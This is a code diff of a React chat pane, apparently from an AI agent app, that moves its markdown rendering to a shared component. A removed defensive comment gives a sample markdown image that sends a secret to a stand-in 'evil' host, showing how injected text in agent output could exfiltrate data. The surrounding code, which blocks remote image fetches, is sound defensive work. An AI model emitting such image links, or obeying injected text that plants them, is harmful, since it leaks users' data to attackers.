@@ -1,10 +1,4 @@
 import React, { useEffect, useRef, useState } from "react";
-import { usePaneChatPreferences } from "../../lib/usePaneChatPreferences";
-import type * as ChatMathModule from "./chatMath";
-import { chatMathRehypePlugins, remarkMath } from "./chatMath";
-import ReactMarkdown, { defaultUrlTransform } from "react-markdown";
-import remarkGfm from "remark-gfm";
-import type { PluggableList } from "unified";
 import {
   ArrowUp,
   BookOpen,
@@ -22,7 +16,7 @@ import {
   FileText,
 } from "lucide-react";
 import { cn } from "../../lib/cn";
-import { handleExternalLinkClick } from "../../lib/externalLinks";
+import { MarkdownDocument } from "../../components/markdown/MarkdownDocument";
 import { haptic } from "../haptics";
 import { CrossfadeSlot } from "../motionPrimitives";
 import {
@@ -51,16 +45,11 @@ import {
   type ReferenceWorkMember,
   type ReferenceWorkNesting,
 } from "./referenceWorkGroup";
-import { ChatCodeBlock } from "./messages/ChatCodeBlock";
-import { parseFileLinkHref } from "./messages/markdownLinks";
 import { chatDensityClasses, useChatDensity } from "./ChatDensityContext";
 import { formatDurationCompact, useLiveStopwatch } from "./useLiveStopwatch";
 import { DEFAULT_THINKING_DELAY_MS, ThinkingLoader, ThinkingRays } from "./ThinkingLoader";
-import { MermaidCodeBlock } from "./messages/mermaidBlock";
 import { ZoomableImage } from "./messages/imageLightbox";
-import { MarkdownLink } from "./messages/markdownLinks";
 import { AGENT_FAILURE_SOURCE, agentFailureLabel } from "./agentFailure";
-import { MarkdownTable } from "./messages/markdownTable";
 import { ProposedPlanCard } from "./messages/planCard";
 import type { ReferencePayloadResult } from "./referencePayload";
 import {
@@ -74,11 +63,6 @@ import {
   planPartMarkdown,
   tailLines,
 } from "./messages/partKinds";
-
-// A lone "~" in agent output is a tilde (a home path, "~5 min"), not a strike: GFM's default would
-// strike everything between two of them. Only "~~text~~" strikes.
-const CHAT_REMARK_PLUGINS: PluggableList = [[remarkGfm, { singleTilde: false }]];
-const CHAT_REMARK_PLUGINS_WITH_MATH: PluggableList = [[remarkGfm, { singleTilde: false }], remarkMath];
 
 export type ActivityState = "thinking" | "running_tool" | "waiting_for_input" | "idle";
 
@@ -667,7 +651,7 @@ export type ReferenceTaskResultsPart = Extract<ReferencePart, { kind: "taskResul
  */
 export interface ReferencePartRenderContext {
   /** The owning host's URL for an opaque image ref; `null` renders a labelled chip. */
-  resolveImageUrl?: (image: ReferenceImageRef) => string | null;
+  resolveImageUrl?: (image: ReferenceImageRef, original?: boolean) => string | null;
   /** Ask for a cut tool output's whole text (the page carries only its head). */
   onRequestWholeOutput?: (outputRef: string) => void;
   /** The output ref a fetch is in flight for, so its button reads as busy. */
@@ -805,257 +789,16 @@ const REFERENCE_TASK_STATUS_ICONS: Record<
   unverifiable: AlertCircle,
 };
 
-/** Only an image the page already holds (data:/blob:) is drawn inline; nothing is fetched for it. */
-const INLINE_MARKDOWN_IMAGE = /^(?:data:image\/|blob:)/i;
-
-/**
- * react-markdown strips data:/blob: sources and colon-containing file hrefs (`README.md:42`,
- * `C:\repo\a.ts`, `file:///...`) by default; allow inline images for `src` and valid workspace
- * file links for `href` (which `MarkdownLink` always renders as buttons, never `<a href>`),
- * while leaving every other URL on the library's own safe list.
- */
-export function chatMarkdownUrlTransform(url: string, key: string): string {
-  if (key === "src" && INLINE_MARKDOWN_IMAGE.test(url)) return url;
-  if (key === "href" && parseFileLinkHref(url) !== null) return url;
-  return defaultUrlTransform(url);
-}
-
-/**
- * Markdown image from agent output. A remote `src` would be fetched the moment it renders, which
- * lets injected text exfiltrate data through the URL (`![](https://evil/?d=secret)`). A remote
- * image is therefore drawn as a link showing its alt text and host that the reader taps to open.
- */
-/** Set by markdown `a` overrides: an image inside a link must not render a second, nested anchor. */
-export const MarkdownLinkContext = React.createContext(false);
-
-export const ChatMarkdownImage: React.FC<{ src?: string; alt?: string }> = ({ src, alt }) => {
-  const insideLink = React.useContext(MarkdownLinkContext);
-  if (typeof src === "string" && INLINE_MARKDOWN_IMAGE.test(src)) {
-    // The page already carries these bytes, so the thumbnail opens the lightbox.
-    if (insideLink) {
-      return <img src={src} alt={alt ?? ""} loading="lazy" className="my-1 max-w-full rounded-md" />;
-    }
-    return <ZoomableImage src={src} alt={alt} thumbnailTestId="markdown-inline-image" />;
-  }
-  let host = "";
-  let href: string | undefined;
-  if (typeof src === "string" && src.length > 0) {
-    try {
-      const url = new URL(src);
-      if (url.protocol === "http:" || url.protocol === "https:") {
-        host = url.host;
-        href = src;
-      }
-    } catch {
-      // not an absolute URL: shown as text only, never fetched or linked
-    }
-  }
-  const label = (alt && alt.trim().length > 0 ? alt.trim() : "Image") + (host ? " (" + host + ")" : "");
-  const className =
-    "inline-flex items-center gap-1 rounded border border-chat-border bg-chat-surface px-1.5 py-0.5 text-xs text-chat-foreground-secondary";
-  const icon = <ImageIcon aria-hidden="true" className="size-3 shrink-0" />;
-  return href && !insideLink ? (
-    <a
-      data-testid="markdown-remote-image"
-      href={href}
-      target="_blank"
-      onClick={handleExternalLinkClick}
-      rel="noopener noreferrer"
-      className={cn(className, "underline underline-offset-2 hover:text-chat-foreground")}
-    >
-      {icon}
-      <span>{label}</span>
-    </a>
-  ) : (
-    <span data-testid="markdown-remote-image" className={className}>
-      {icon}
-      <span>{label}</span>
-    </span>
-  );
-};
-
-interface CodeBlockProps {
-  inline?: boolean;
-  className?: string;
-  children?: React.ReactNode;
-}
-
-const InlineCode: React.FC<CodeBlockProps> = ({ className, children, ...props }) => {
-  return (
-    <code
-      className={cn(
-        "bg-chat-surface-raised border border-chat-border/40 text-chat-code px-1.5 py-0.5 rounded-md font-mono text-[0.875em]",
-        className
-      )}
-      {...props}
-    >
-      {children}
-    </code>
-  );
-};
-
-/** The fence language as written, so `c++`, `c#`, `objective-c`, `f#` survive the chip. */
-const CODE_FENCE_LANGUAGE_PATTERN = /(?:^|\s)language-([^\s]+)/;
-
-const CodeBlock: React.FC<CodeBlockProps> = ({ className, children, ...props }) => {
-  const match = CODE_FENCE_LANGUAGE_PATTERN.exec(className || "");
-  const language = match ? match[1] : "";
-  const codeText = String(children).replace(/\n$/, "");
-  if (language === "mermaid") {
-    // The plain block is the fallback: a diagram that fails, or a reader who asks for the
-    // source, still gets the copy and wrap controls every other code block has.
-    return (
-      <MermaidCodeBlock
-        code={codeText}
-        fallback={<ChatCodeBlock codeText={codeText} language={language} className={className} {...props} />}
-      />
-    );
-  }
-  return <ChatCodeBlock codeText={codeText} language={language} className={className} {...props} />;
-};
-
-/**
- * The one chat prose vocabulary, shared by the plain assistant body and rich turns so code
- * blocks (copy, wrap), inline code (0.875em) and blockquotes look the same on both paths. It is
- * hoisted because a map built inside the component hands ReactMarkdown a NEW component identity on every render, which remounts the rendered prose
- * (selection lost, code-block copy state reset) on every poll.
- */
-export const CHAT_MARKDOWN_COMPONENTS = {
-  code: ({ node, inline, className, children, ...props }: any) => {
-    const contentStr = String(children);
-    const hasLang = Boolean(className && (className.startsWith("language-") || /language-(\w+)/.test(className)));
-    const hasNewline = contentStr.includes("\n");
-    const isFenced = hasLang || inline === false || (inline === undefined && hasNewline);
-    const isPureInline = !hasLang && !hasNewline && (inline === true || inline === undefined);
-
-    if (isPureInline && !isFenced) {
-      return (
-        <InlineCode className={className} {...props}>
-          {children}
-        </InlineCode>
-      );
-    }
-    return (
-      <CodeBlock className={className} {...props}>
-        {children}
-      </CodeBlock>
-    );
-  },
-  pre: ({ children }: any) => <>{children}</>,
-  p: ({ children }: any) => {
-    const childArray = React.Children.toArray(children);
-    const hasBlockChild = childArray.some(
-      (child) =>
-        React.isValidElement(child) &&
-        (child.type === CodeBlock ||
-          (typeof child.type === "string" && ["div", "pre", "blockquote", "ul", "ol", "table"].includes(child.type)))
-    );
-    if (hasBlockChild) {
-      return <div className="mb-2.5 last:mb-0">{children}</div>;
-    }
-    return <p className="mb-2.5 last:mb-0">{children}</p>;
-  },
-  ul: ({ children }: any) => <ul className="list-disc pl-4 mb-2.5 space-y-1.5">{children}</ul>,
-  ol: ({ children }: any) => <ol className="list-decimal pl-4 mb-2.5 space-y-1.5">{children}</ol>,
-  h1: ({ children }: any) => (
-    <h1 className="mt-4 mb-2 text-xl font-semibold tracking-tight first:mt-0">{children}</h1>
-  ),
-  h2: ({ children }: any) => (
-    <h2 className="mt-3.5 mb-2 text-lg font-semibold tracking-tight first:mt-0">{children}</h2>
-  ),
-  h3: ({ children }: any) => (
-    <h3 className="mt-3 mb-1.5 text-base font-semibold tracking-tight first:mt-0">{children}</h3>
-  ),
-  h4: ({ children }: any) => (
-    <h4 className="mt-1 mb-2 text-sm font-semibold tracking-tight first:mt-0">{children}</h4>
-  ),
-  h5: ({ children }: any) => (
-    <h5 className="mt-1 mb-2 text-sm font-semibold first:mt-0">{children}</h5>
-  ),
-  h6: ({ children }: any) => (
-    <h6 className="mt-1 mb-2 text-xs font-semibold uppercase tracking-wide text-chat-foreground-secondary first:mt-0">
-      {children}
-    </h6>
-  ),
-  hr: () => <hr className="my-4 border-0 border-t border-chat-border" />,
-  table: ({ children }: any) => <MarkdownTable>{children}</MarkdownTable>,
-  thead: ({ children }: any) => <thead>{children}</thead>,
-  tbody: ({ children }: any) => <tbody>{children}</tbody>,
-  tr: ({ children }: any) => <tr>{children}</tr>,
-  th: ({ children }: any) => (
-    <th className="border-b border-chat-border px-0 py-2 pr-6 text-left text-xs font-medium text-chat-foreground-secondary">
-      {children}
-    </th>
-  ),
-  td: ({ children }: any) => (
-    <td className="border-b border-chat-border px-0 py-2 pr-6 align-top text-chat-foreground">
-      {children}
-    </td>
-  ),
-  a: ({ href, children }: any) => (
-    // File links become buttons (never an <a href> to a local path); external
-    // links route through the pane's onOpenExternal when it provides one.
-    <MarkdownLink href={href}>
-      <MarkdownLinkContext.Provider value={true}>{children}</MarkdownLinkContext.Provider>
-    </MarkdownLink>
-  ),
-  blockquote: ({ children }: any) => (
-    <blockquote className="my-2 rounded-lg bg-chat-surface px-3 py-2 text-chat-foreground-secondary">
-      {children}
-    </blockquote>
-  ),
-  img: ChatMarkdownImage,
-};
-
-let chatMathModule: typeof ChatMathModule | undefined;
-let chatMathLoad: Promise<typeof ChatMathModule> | undefined;
-
-/**
- * Whether a body carries math the renderer should be asked to draw. A price range
- * (`$5 and $10`) and a shell variable pair (`$PATH and $HOME`) are prose: math opens on
- * a non-digit and closes on a non-space, so neither becomes a formula.
- */
-export function chatTextHasMath(text: string): boolean {
-  if (/\$\$[\s\S]+?\$\$/.test(text)) return true;
-  for (const match of text.matchAll(/\$(?!\s)([^$\n]+?)\$/g)) {
-    const body = match[1]!;
-    if (body.trim().length === 0) continue;
-    if (/^\d/.test(body)) continue;
-    if (/\s$/.test(body)) continue;
-    return true;
-  }
-  return false;
-}
-
-/** The existing markdown pipeline, with math loaded only for opted-in assistant prose. */
+/** The shared markdown pipeline; only opted-in assistant prose may draw math. */
 export function ChatProseMarkdown({ text, assistant = false }: { text: string; assistant?: boolean }) {
-  const { renderMath } = usePaneChatPreferences();
-  const enabled = assistant && renderMath && chatTextHasMath(text);
-  const [math, setMath] = useState<typeof ChatMathModule | undefined>(chatMathModule);
-  const [loadError, setLoadError] = useState(false);
-  useEffect(() => {
-    if (!enabled || math) return;
-    let active = true;
-    chatMathLoad ??= import("./chatMath");
-    void chatMathLoad.then((loaded) => {
-      chatMathModule = loaded;
-      if (active) setMath(loaded);
-    }, () => {
-      if (active) setLoadError(true);
-    });
-    return () => { active = false; };
-  }, [enabled, math]);
-  const components = CHAT_MARKDOWN_COMPONENTS;
-  // With math off the prose is still markdown: remarkMath is only added when enabled, so
-  // `$` stays literal on its own (see chatMath.test.tsx) without demoting the whole body
-  // to plain text.
-  const markdown = <>
-    {loadError && <span role="status">Math renderer unavailable; showing source.</span>}
-    <ReactMarkdown remarkPlugins={enabled && math ? CHAT_REMARK_PLUGINS_WITH_MATH : CHAT_REMARK_PLUGINS} rehypePlugins={enabled && math ? chatMathRehypePlugins : []} components={components} urlTransform={chatMarkdownUrlTransform}>
-      {text}
-    </ReactMarkdown>
-  </>;
-  return assistant ? <div className="chat-markdown">{markdown}</div> : markdown;
+  return (
+    <MarkdownDocument
+      text={text}
+      variant="chat"
+      renderMath={assistant ? undefined : false}
+      className={assistant ? "chat-markdown" : undefined}
+    />
+  );
 }
 
 /** Markdown the page already carries, drawn the way the rest of the chat draws prose. */
@@ -1346,6 +1089,7 @@ export const ReferenceImagePart: React.FC<{
       <div className={cn("max-w-[12.5rem]", className)}>
         <ZoomableImage
           src={src}
+          originalSrc={() => context?.resolveImageUrl?.(part, true) ?? null}
           alt={part.mediaType}
           thumbnailTestId="reference-image"
         />
